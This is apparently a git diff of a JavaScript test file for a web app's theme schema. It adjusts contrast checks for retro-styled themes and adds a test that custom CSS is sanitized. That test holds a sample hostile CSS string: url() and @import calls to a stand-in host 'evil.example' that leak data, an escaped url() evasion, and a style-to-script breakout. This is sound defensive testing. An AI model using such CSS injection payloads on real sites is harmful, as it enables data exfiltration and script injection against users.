@@ -1,6 +1,6 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
-import { cleanLook, cleanTheme, cleanThemes, contrast, derive, fromAccent } from '../../public/app/core/theme-schema.js';
+import { cleanCss, cleanLook, cleanTheme, cleanThemes, contrast, derive, fromAccent, readableOn } from '../../public/app/core/theme-schema.js';
 import { PRESETS } from '../../public/app/core/theme-presets.js';
 
 const good = { id: 'my-abcd1234', name: 'Mine', base: 'dark', colors: { bg: '#000000', panel: '#111111', line: '#222222', ink: '#FFFFFF', muted: '#999999', accent: '#ff00aa' } };
@@ -30,9 +30,22 @@ test('every built-in theme is valid and readable', () => {
   for (const p of PRESETS) {
     assert.ok(cleanTheme(p), p.id);
     const c = derive(p);
-    assert.ok(contrast(c.ink, c.bg) >= 7, `${p.id}: text on background ${contrast(c.ink, c.bg)}`);
+    // Retro styles draw text on window panels; the desktop behind them gets its own readable text color.
+    if (p.style === 'modern') assert.ok(contrast(c.ink, c.bg) >= 7, `${p.id}: text on background ${contrast(c.ink, c.bg)}`);
+    else assert.ok(contrast(c.ink, c.panel) >= 7 && contrast(readableOn(c.bg), c.bg) >= 4.5, `${p.id}: text on windows and desktop`);
     assert.ok(contrast(c.muted, c.panel) >= 3, `${p.id}: muted text ${contrast(c.muted, c.panel)}`);
     assert.ok(contrast(c.accentInk, c.accent) >= 3, `${p.id}: accent text ${contrast(c.accentInk, c.accent)}`);
   }
   for (const base of ['dark', 'light']) { const c = derive({ base, colors: fromAccent('#3b82f6', base) }); assert.ok(contrast(c.ink, c.bg) >= 7, base); }
+});
+
+test('custom CSS can restyle, but not load or send anything', () => {
+  const css = cleanCss('.card{color:red;background:url(https://evil.example/x?leak)} @import url(//evil.example/a.css); .x{background:url( "data:image/png;base64,AAAA" )} .y{background:u\\72l(//evil.example)} </style><script>alert(1)</script> .z{behavior:url(x.htc)}');
+  assert.match(css, /\.card\{color:red/);
+  assert.match(css, /data:image\/png/);
+  assert.doesNotMatch(css, /url\([^)]*evil|@import|<\/?style|\\|behavior:/i);
+  assert.equal(cleanCss('a'.repeat(40000)).length, 16 << 10);
+  const t = cleanTheme({ ...good, style: 'win98', css: '.a{}' }); assert.deepEqual([t.style, t.css], ['win98', '.a{}']);
+  assert.equal(cleanTheme({ ...good, style: 'bogus', css: '' }).style, 'modern');
+  assert.equal(cleanTheme({ ...good, css: '' }).css, undefined);
 });
